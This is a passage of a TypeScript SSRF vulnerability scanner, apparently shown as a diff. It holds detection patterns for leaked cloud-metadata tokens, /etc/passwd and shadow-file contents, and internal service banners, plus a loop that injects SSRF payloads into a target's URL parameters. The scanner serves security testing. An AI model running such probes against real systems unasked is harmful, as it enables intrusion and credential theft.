+  1621→    }
+  1622→
+  1623→    // Azure Metadata Patterns
+  1624→    const azurePatterns = [
+  1625→      { pattern: /"name"\s*:\s*"[^"]+",\s*\n\s*"location"\s*:\s*"[^"]+"/im, desc: 'VM Name & Location' },
+  1626→      { pattern: /"subscriptionId"\s*:\s*"[^"]{20,}"/i, desc: 'Subscription ID' },
+  1627→      { pattern: /"resourceGroupName"\s*:\s*"[^"]+"/i, desc: 'Resource Group' },
+  1628→      { pattern: /"vmId"\s*:\s*"[a-f0-9-]{36}"/i, desc: 'VM UUID' },
+  1629→      { pattern: /"access_token"\s*:\s*"eyJ[a-zA-Z0-9_-]+/i, desc: 'JWT Token' },
+  1630→      { pattern: /"expires_on"\s*:\s*"\d+"/i, desc: 'Token Expiry' },
+  1631→    ];
+  1632→
+  1633→    for (const azp of azurePatterns) {
+  1634→      if (azp.pattern.test(body)) {
+  1635→        return {
+  1636→          detected: true,
+  1637→          confidence: 0.95,
+  1638→          evidence: `Azure Metadata: ${azp.desc} detected`
+  1639→        };
+  1640→      }
+  1641→    }
+  1642→
+  1643→    // Generic cloud indicators
+  1644→    if (body.includes('meta-data') || body.includes('metadata')) {
+  1645→      if (body.length > 50 && body.includes('iam') || body.includes('security-credentials')) {
+  1646→        return {
+  1647→          detected: true,
+  1648→          confidence: 0.85,
+  1649→          evidence: 'Cloud metadata structure detected (IAM/credentials reference)'
+  1650→        };
+  1651→      }
+  1652→    }
+  1653→
+  1654→    return { detected: false, confidence: 0, evidence: '' };
+  1655→  }
+  1656→
+  1657→  /**
+  1658→   * Detect file content in response (for file:// protocol)
+  1659→   */
+  1660→  private detectFileContent(body: string): { detected: boolean; confidence: number; evidence: string } {
+  1661→    
+  1662→    // Unix/Linux file patterns
+  1663→    const unixFilePatterns = [
+  1664→      { pattern: /^root:.*:0:0:.*:\/root:\/bin\/bash/m, desc: '/etc/passwd root entry' },
+  1665→      { pattern: /^[\w-]+:x:\d+:\d+:.*$/m, desc: 'passwd format line' },
+  1666→      { pattern: /\/bin\/bash|\/bin\/sh|\/usr\/sbin\/nologin|\/bin\/false/, desc: 'Shell paths' },
+  1667→      { pattern: /^127\.0\.0\.1\s+localhost/m, desc: '/etc/hosts localhost' },
+  1668→      { pattern: /^::1\s+localhost/m, desc: '/etc/hosts IPv6' },
+  1669→      { pattern: /^nameserver\s+\d+\.\d+\.\d+\.\d+/m, desc: 'resolv.conf nameserver' },
+  1670→      { pattern: /^PATH=/m, desc: 'Environment variable' },
+  1671→      { pattern: /^HOME=/m, desc: 'HOME variable' },
+  1672→      { pattern: /^[A-Z_]+=[\/\w.:]+/m, desc: 'Env var format' },
+  1673→    ];
+  1674→
+  1675→    for (const fp of unixFilePatterns) {
+  1676→      if (fp.pattern.test(body)) {
+  1677→        return {
+  1678→          detected: true,
+  1679→          confidence: 0.95,
+  1680→          evidence: `File content: ${fp.desc}`
+  1681→        };
+  1682→      }
+  1683→    }
+  1684→
+  1685→    // Windows file patterns
+  1686→    const windowsFilePatterns = [
+  1687→      { pattern: /\[fonts\]/i, desc: 'win.ini fonts section' },
+  1688→      { pattern: /\[extensions\]/i, desc: 'system.ini extensions' },
+  1689→      { pattern: /for 16-bit app support/i, desc: 'system.ini legacy text' },
+  1690→      { pattern: /BOOT\.INI/i, desc: 'boot.ini reference' },
+  1691→    ];
+  1692→
+  1693→    for (const wp of windowsFilePatterns) {
+  1694→      if (wp.pattern.test(body)) {
+  1695→        return {
+  1696→          detected: true,
+  1697→          confidence: 0.92,
+  1698→          evidence: `File content: ${wp.desc}`
+  1699→        };
+  1700→      }
+  1701→    }
+  1702→
+  1703→    // Shadow file patterns (higher privilege)
+  1704→    if (/^root:[!$6]$/.test(body) || /^\$[156]\$/.test(body)) {
+  1705→      return {
+  1706→        detected: true,
+  1707→        confidence: 0.98,
+  1708→        evidence: 'Password hash format detected (shadow file)'
+  1709→      };
+  1710→    }
+  1711→
+  1712→    return { detected: false, confidence: 0, evidence: '' };
+  1713→  }
+  1714→
+  1715→  /**
+  1716→   * Detect service fingerprints in response
+  1717→   */
+  1718→  private detectServiceFingerprint(
+  1719→    body: string,
+  1720→    port?: number
+  1721→  ): { detected: boolean; confidence: number; evidence: string } {
+  1722→    
+  1723→    // Redis
+  1724→    if (body.includes('redis_version') || body.includes('# Server') || body.includes('# Clients')) {
+  1725→      return {
+  1726→        detected: true,
+  1727→        confidence: 0.97,
+  1728→        evidence: `Redis server response: ${body.substring(0, 100)}`
+  1729→      };
+  1730→    }
+  1731→
+  1732→    // MySQL
+  1733→    if (body.includes('mysql') || (/\d\.\d+\.\d+/.test(body) && body.includes('host'))) {
+  1734→      return {
+  1735→        detected: true,
+  1736→        confidence: 0.92,
+  1737→        evidence: `MySQL-like response detected`
+  1738→      };
+  1739→    }
+  1740→
+  1741→    // PostgreSQL
+  1742→    if (body.includes('postgresql') || body.includes('3.0') || body.includes('authentication')) {
+  1743→      return {
+  1744→        detected: true,
+  1745→        confidence: 0.90,
+  1746→        evidence: `PostgreSQL-like response detected`
+  1747→      };
+  1748→    }
+  1749→
+  1750→    // Elasticsearch
+  1751→    if (body.includes('cluster_name') || body.includes('"version"') && body.includes('lucene')) {
+  1752→      return {
+  1753→        detected: true,
+  1754→        confidence: 0.94,
+  1755→        evidence: `Elasticsearch cluster response`
+  1756→      };
+  1757→    }
+  1758→
+  1759→    // Prometheus
+  1760→    if (body.includes('prometheus') || body.includes('alertmanager') || body.includes('tsdb')) {
+  1761→      return {
+  1762→        detected: true,
+  1763→        confidence: 0.92,
+  1764→        evidence: `Prometheus monitoring response`
+  1765→      };
+  1766→    }
+  1767→
+  1768→    // Consul
+  1769→    if (body.includes('consul') || (body.includes('services') && body.includes('nodes'))) {
+  1770→      return {
+  1771→        detected: true,
+  1772→        confidence: 0.90,
+  1773→        evidence: `Consul service discovery response`
+  1774→      };
+  1775→    }
+  1776→
+  1777→    // etcd
+  1778→    if (body.includes('etcdserver') || body.includes('cluster') && body.includes('members')) {
+  1779→      return {
+  1780→        detected: true,
+  1781→        confidence: 0.90,
+  1782→        evidence: `etcd key-value store response`
+  1783→      };
+  1784→    }
+  1785→
+  1786→    // SMTP
+  1787→    if (/^220/.test(body) && (body.includes('SMTP') || body.includes('ESMTP') || body.includes('Postfix') || body.includes('Sendmail'))) {
+  1788→      return {
+  1789→        detected: true,
+  1790→        confidence: 0.88,
+  1791→        evidence: `SMTP server banner: ${body.substring(0, 80)}`
+  1792→      };
+  1793→    }
+  1794→
+  1795→    // FTP
+  1796→    if (/^220/.test(body) && (body.includes('FTP') || body.includes('vsftpd') || body.includes('FileZilla'))) {
+  1797→      return {
+  1798→        detected: true,
+  1799→        confidence: 0.88,
+  1800→        evidence: `FTP server response: ${body.substring(0, 80)}`
+  1801→      };
+  1802→    }
+  1803→
+  1804→    // Generic service response (non-HTML content that isn't an error page)
+  1805→    if (body.length > 10 && !body.toLowerCase().includes('<html') && !body.toLowerCase().includes('<!doctype')) {
+  1806→      if (!body.toLowerCase().includes('error') && !body.toLowerCase().includes('not found')) {
+  1807→        return {
+  1808→          detected: true,
+  1809→          confidence: 0.65,
+  1810→          evidence: `Non-HTML service response (${body.length} bytes)`
+  1811→        };
+  1812→      }
+  1813→    }
+  1814→
+  1815→    return { detected: false, confidence: 0, evidence: '' };
+  1816→  }
+  1817→
+  1818→  /**
+  1819→   * Detect malicious redirect targets
+  1820→   */
+  1821→  private detectMaliciousRedirect(location: string): { detected: boolean; confidence: number; evidence: string } {
+  1822→    if (!location) return { detected: false, confidence: 0, evidence: '' };
+  1823→
+  1824→    const dangerousTargets = [
+  1825→      /127\.0\.0\.1/,
+  1826→      /localhost/i,
+  1827→      /169\.254\.169\.254/,
+  1828→      /10\.\d+\.\d+\.\d+/,
+  1829→      /172\.(1[6-9]|2\d|3[01])\.\d+\.\d+/,
+  1830→      /192\.168\.\d+\.\d+/,
+  1831→      /0x7f000001/,
+  1832→      /\[::1\]/,
+  1833→      /metadata\.(google|azure|amazon|alibaba)\.*/i,
+  1834→    ];
+  1835→
+  1836→    for (const dt of dangerousTargets) {
+  1837→      if (dt.test(location)) {
+  1838→        return {
+  1839→          detected: true,
+  1840→          confidence: 0.90,
+  1841→          evidence: `Redirect to internal/sensitive target: ${location.substring(0, 100)}`
+  1842→        };
+  1843→      }
+  1844→    }
+  1845→
+  1846→    return { detected: false, confidence: 0, evidence: '' };
+  1847→  }
+  1848→
+  1849→  /**
+  1850→   * Check for internal content indicators
+  1851→   */
+  1852→  private hasInternalContent(body: string): boolean {
+  1853→    const internalIndicators = [
+  1854→      /localhost/i,
+  1855→      /127\.0\.0\.1/i,
+  1856→      /10\.\d+\.\d+\.\d+/,
+  1857→      /172\.(1[6-9]|2\d|3[01])\.\d+\.\d+/,
+  1858→      /192\.168\.\d+\.\d+/,
+  1859→      /internal/i,
+  1860→      /admin/i,
+  1861→      /dashboard/i,
+  1862→      /management/i,
+  1863→      /private/i,
+  1864→      /staging/i,
+  1865→      /development/i,
+  1866→    ];
+  1867→
+  1868→    return internalIndicators.some(p => p.test(body));
+  1869→  }
+  1870→
+  1871→  /**
+  1872→   * Analyze errors for SSRF indicators
+  1873→   */
+  1874→  private analyzeErrorForSSRF(
+  1875→    error: unknown,
+  1876→    payload: SsrfTestPayload,
+  1877→    responseTime: number,
+  1878→    baseline?: BaselineResult
+  1879→  ): { isVulnerable: boolean; confidence: number; evidence: string; detectionMethod: SSRFTestResult['detectionMethod'] } {
+  1880→    
+  1881→    const errorMsg = error instanceof Error ? error.message : String(error);
+  1882→    
+  1883→    // Connection refused = we reached the host but port was closed
+  1884→    if (errorMsg.includes('Connection refused') || errorMsg.includes('ECONNREFUSED')) {
+  1885→      return {
+  1886→        isVulnerable: true,
+  1887→        confidence: 0.70,
+  1888→        evidence: `Connection refused to ${payload.targetHost}:${payload.targetPort || 80} - host reachable`,
+  1889→        detectionMethod: 'error-message'
+  1890→      };
+  1891→    }
+  1892→
+  1893→    // Connection reset = host exists
+  1894→    if (errorMsg.includes('Connection reset') || errorMsg.includes('ECONNRESET')) {
+  1895→      return {
+  1896→        isVulnerable: true,
+  1897→        confidence: 0.68,
+  1898→        evidence: `Connection reset by ${payload.targetHost} - host reachable`,
+  1899→        detectionMethod: 'error-message'
+  1900→      };
+  1901→    }
+  1902→
+  1903→    // Timeout on internal target could mean slow service
+  1904→    if (errorMsg.includes('abort') || errorMsg.includes('timeout') || errorMsg.includes('AbortError')) {
+  1905→      if (payload.isBlind && responseTime > (payload.expectedDelayMs || 5000) * 0.6) {
+  1906→        return {
+  1907→          isVulnerable: true,
+  1908→          confidence: 0.72,
+  1909→          evidence: `Timeout after ${responseTime}ms - possible slow internal service`,
+  1910→          detectionMethod: 'timing'
+  1911→        };
+  1912→      }
+  1913→    }
+  1914→
+  1915→    // DNS resolution failure for known-good addresses is interesting
+  1916→    if (errorMsg.includes('ENOTFOUND') || errorMsg.includes('DNS')) {
+  1917→      // These are expected for some bypass techniques
+  1918→      return {
+  1919→        isVulnerable: false,
+  1920→        confidence: 0,
+  1921→        evidence: '',
+  1922→        detectionMethod: 'error-message'
+  1923→      };
+  1924→    }
+  1925→
+  1926→    return { isVulnerable: false, confidence: 0, evidence: '', detectionMethod: 'error-message' };
+  1927→  }
+  1928→
+  1929→  /**
+  1930→   * Main scan execution method
+  1931→   */
+  1932→  async scan(request: ScanRequest): Promise<ScanResult> {
+  1933→    const startTime = Date.now();
+  1934→    
+  1935→    try {
+  1936→      console.log(`[SSRF Scanner] Starting scan: ${request.target}`);
+  1937→      
+  1938→      // Parse target URL
+  1939→      let targetUrl: URL;
+  1940→      try {
+  1941→        targetUrl = new URL(request.target);
+  1942→      } catch {
+  1943→        throw new Error(`Invalid target URL: ${request.target}`);
+  1944→      }
+  1945→
+  1946→      // Configure options
+  1947→      this.timeout = request.timeout || 15000;
+  1948→      this.delayThreshold = request.delayThreshold || 5000;
+  1949→
+  1950→      // Step 1: Establish baseline
+  1951→      console.log('[SSRF Scanner] Establishing baseline response...');
+  1952→      const baseline = await this.establishBaseline(
+  1953→        request.target,
+  1954→        request.method || 'GET',
+  1955→        request.headers
+  1956→      );
+  1957→      console.log(`[SSRF Scanner] Baseline: ${baseline.responseTimeMs}ms, Status: ${baseline.statusCode}, Body: ${baseline.bodyLength} bytes`);
+  1958→
+  1959→      // Step 2: Select payloads to test
+  1960→      let payloadsToTest = [...SSRF_PAYLOADS];
+  1961→      
+  1962→      if (request.scanTypes && request.scanTypes.length > 0) {
+  1963→        payloadsToTest = payloadsToTest.filter(p =>
+  1964→          request.scanTypes!.some(t => p.category.includes(t) || p.subcategory.includes(t))
+  1965→        );
+  1966→      }
+  1967→
+  1968→      // Prioritize critical payloads first
+  1969→      payloadsToTest.sort((a, b) => {
+  1970→        const severityOrder = { critical: 0, high: 1, medium: 2, low: 3, info: 4 };
+  1971→        return (severityOrder[a.severity] || 5) - (severityOrder[b.severity] || 5);
+  1972→      });
+  1973→
+  1974→      // Limit total payloads to prevent excessive scanning
+  1975→      payloadsToTest = payloadsToTest.slice(0, 100);
+  1976→
+  1977→      console.log(`[SSRF Scanner] Testing ${payloadsToTest.length} payloads`);
+  1978→
+  1979→      // Step 3: Extract parameters to test
+  1980→      const paramsToTest = this.extractParameters(targetUrl, request.params);
+  1981→      
+  1982→      // If no params found, use common parameter names
+  1983→      const testParams = paramsToTest.length > 0 
+  1984→        ? paramsToTest 
+  1985→        : [{ name: 'url', value: '' }, { name: 'target', value: '' }, { name: 'uri', value: '' }, { name: 'path', value: '' }, { name: 'dest', value: '' }, { name: 'redirect', value: '' }, { name: 'callback', value: '' }, { name: 'return_to', value: '' }, { name: 'next', value: '' }, { name: 'link', value: '' }];
+  1986→
+  1987→      // Step 4: Execute tests
+  1988→      const testResults: SSRFTestResult[] = [];
+  1989→      const vulnerabilities: Vulnerability[] = [];
+  1990→
+  1991→      for (const param of testParams.slice(0, 3)) { // Max 3 params to prevent excessive tests
+  1992→        for (const payload of payloadsToTest) {
+  1993→          const result = await this.executeSSRFTest(
+  1994→            request.target,
+  1995→            param.name,
+  1996→            param.value,
+  1997→            payload,
+  1998→            request.method || 'GET',
+  1999→            request.headers,
+  2000→            baseline
+
+[showing lines 1-2000 of 2283; use offset=2001 with limit to continue reading]
